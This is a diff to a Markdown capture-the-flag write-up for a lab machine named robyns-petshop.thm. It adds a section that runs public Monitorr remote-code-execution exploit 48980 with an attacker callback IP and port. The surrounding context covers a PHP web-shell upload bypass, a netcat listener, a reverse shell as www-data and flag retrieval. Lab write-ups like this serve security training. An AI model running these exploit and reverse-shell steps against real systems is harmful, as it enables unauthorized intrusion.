@@ -272,8 +272,32 @@ Analyzing network traffic on `monitorr.robyns-petshop.thm` via Browser Developer
 *Figure 4: Identifying the `isHuman: "1"` request cookie in Browser Developer Tools*
 
 ---
+### 2.7 Exploitation: Monitorr RCE (EDB-ID: 48980)
 
-### 2.7 Exploitation: File Upload Bypass & Reverse Shell
+After discovering the vulnerable Monitorr instance at `https://monitorr.robyns-petshop.thm/`, we utilized a public Remote Code Execution (RCE) exploit (`48980.py`) to upload and trigger a malicious shell script on the target server.
+
+#### Command Executed
+
+```bash
+python3 48980.py https://monitorr.robyns-petshop.thm/ 192.168.132.225 443
+```
+***Terminal Output***
+```bash
+└─# python3 48980.py https://monitorr.robyns-petshop.thm/ 192.168.132.225 443
+/usr/lib/python3/dist-packages/urllib3/connectionpool.py:1097: InsecureRequestWarning: Unverified HTTPS request is being made to host '127.0.0.1'. Adding certificate verification is strongly advised. See: https://readthedocs.io
+  warnings.warn(
+A shell script should be uploaded. Now we try to execute it
+/usr/lib/python3/dist-packages/urllib3/connectionpool.py:1097: InsecureRequestWarning: Unverified HTTPS request is being made to host '127.0.0.1'. Adding certificate verification is strongly advised. See: https://readthedocs.io
+  warnings.warn(
+```
+
+> **Note:** The `InsecureRequestWarning` appears because the target uses a self-signed SSL/TLS certificate. The script successfully uploads the payload and attempts execution to establish a reverse shell on port `443`.
+
+## 📸 Proof of Concept (PoC):
+![Monitorr RCE Exploit Execution](./PoC/Screenshot_21.png)
+
+
+### 2.8 Exploitation: File Upload Bypass & Reverse Shell
 
 ### 1. Direct PHP Upload Rejected (Error)
 Initially, attempting to upload a standard PHP web shell (`she_ll.php`) through Burp Suite Repeater failed. The server blocked the request and returned an error stating that the file is not a valid image (`ERROR: she_ll.php is not an Image`).
@@ -341,7 +365,7 @@ nc -lvnp 443
 ![Directory Listing and Reverse Shell Trigger](./PoC/Screenshot_27.png)
 
 
-### 2.8 Gaining Initial Access (Reverse Shell)
+### 2.9 Gaining Initial Access (Reverse Shell)
 After configuring the exploit with the required `isHuman=1` cookie/proxy setup and starting a Netcat listener on port `443`, executing the exploit successfully returned a reverse shell as `www-data`:
 
 **Shell Connection Output:**
@@ -363,7 +387,7 @@ ls -la
 
 ---
 
-### 2.9 Retrieving Flag 1
+### 2.10 Retrieving Flag 1
 Navigating to the `/var/www` directory revealed `flag1.txt`, which was read to capture the first flag:
 ```bash
 cd /var/www
